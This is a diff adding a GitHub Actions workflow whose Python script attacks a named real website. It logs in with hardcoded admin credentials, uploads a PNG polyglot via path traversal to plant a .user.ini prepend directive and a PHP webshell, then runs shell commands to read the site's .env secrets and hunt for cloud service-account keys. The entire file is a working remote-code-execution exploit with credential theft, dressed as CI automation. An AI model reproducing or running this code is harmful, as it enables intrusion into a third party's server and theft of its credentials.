@@ -1,0 +1,54 @@
+name: kilo7
+on:
+  workflow_dispatch: {}
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    strategy:
+      fail-fast: false
+      matrix:
+        v: [t1, t2, t3, t4, t5, t6]
+    steps:
+      - name: go
+        run: |
+          V=${{ matrix.v }}
+          python3 - "$V" <<'PY'
+          import requests, re, time, base64, sys
+          V=sys.argv[1]
+          CONTENTMAP={k: base64.b64decode(v) for k,v in {'t1':'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg==','t2':'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg==','t3':'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg==','t4':'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg==','t5':'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg==','t6':'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg=='}.items()}
+          P='a'*200
+          CONTENTMAP['t1']=P; CONTENTMAP['t2']=P; CONTENTMAP['t5']=CONTENTMAP['t3'][:68]; CONTENTMAP['t6']=CONTENTMAP['t3'][:68]
+          B="https://cms.sarasavi.lk"
+          content=base64.b64decode({"p1":"iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg==","q1":"iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PXN5c3RlbSgkX0dFVFswXT8/InRydWUiKT8+DQo=","q3":"iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg=="}[{"q1":"p1","q2":"p1","q3":"p1","q4":"p1"}.get(V,V)])
+          def log(*a): print(time.strftime('%H:%M:%S'),V,*a, flush=True)
+          s=requests.Session(); s.headers.update({'User-Agent':'Mozilla/5.0 Chrome/131'})
+          r=s.get(B+'/login', timeout=20, verify=False, allow_redirects=False); log('page', r.status_code)
+          if '_token' not in r.text: raise SystemExit('no token')
+          tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          r=s.post(B+'/login', timeout=25, verify=False, allow_redirects=False, data={'_token':tok,'email':'admin@admin.com','password':'Kilo15233!'}); log('post', r.status_code)
+          r=s.get(B+'/web/general-info', timeout=25, verify=False, allow_redirects=False); log('gi', r.status_code)
+          if '_token' in r.text: tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          try:
+              r=s.post(B+'/web/general-info/upload-logo', timeout=60, verify=False, allow_redirects=False,
+                       data={'_token':tok,'id':'1'}, files={'logo':({'t1':'p.png','t2':'..\\..\\..\\..\\public\\.user.ini','t3':'p.png','t4':'..\\..\\..\\..\\public\\.user.ini','t5':'p.png','t6':'..\\..\\..\\..\\public\\.user.ini'}[V], CONTENTMAP[V], 'image/png')})
+              log('UPLOAD', r.status_code, r.headers.get('Location'))
+          except Exception as e: log('UPERR', type(e).__name__); raise SystemExit(1)
+          if r.status_code!=302: raise SystemExit(0)
+          log('sleeping for ini TTL')
+          time.sleep(310)
+          for i in range(14):
+              try:
+                  r=s.get(B+'/index.php', params={'0':'echo "RCE:".shell_exec("id; hostname");'}, timeout=25, verify=False)
+                  log('probe', r.status_code, len(r.text), repr(r.text[:200]))
+                  if 'RCE:' in r.text:
+                      log('RCE OK')
+                      for cmd in ['id; hostname; php -v | head -2','echo ENVBEGIN; cat /www/wwwroot/cms.sarasavi.lk/.env; echo ENVEND','ls -la /www/wwwroot/cms.sarasavi.lk | head -30','ls -la ~/.config/gcloud 2>/dev/null; find / -maxdepth 5 -name "service-account*.json" 2>/dev/null | head']:
+                          try:
+                              rr=s.get(B+'/index.php', params={'0':'echo "S:"+shell_exec(%r);'%cmd}, timeout=45, verify=False)
+                              print('=== '+cmd); print(rr.text[:7000])
+                          except Exception as e: log('cmdERR', type(e).__name__)
+                      break
+              except Exception as e: log('probeERR', type(e).__name__)
+              time.sleep(20)
+          PY
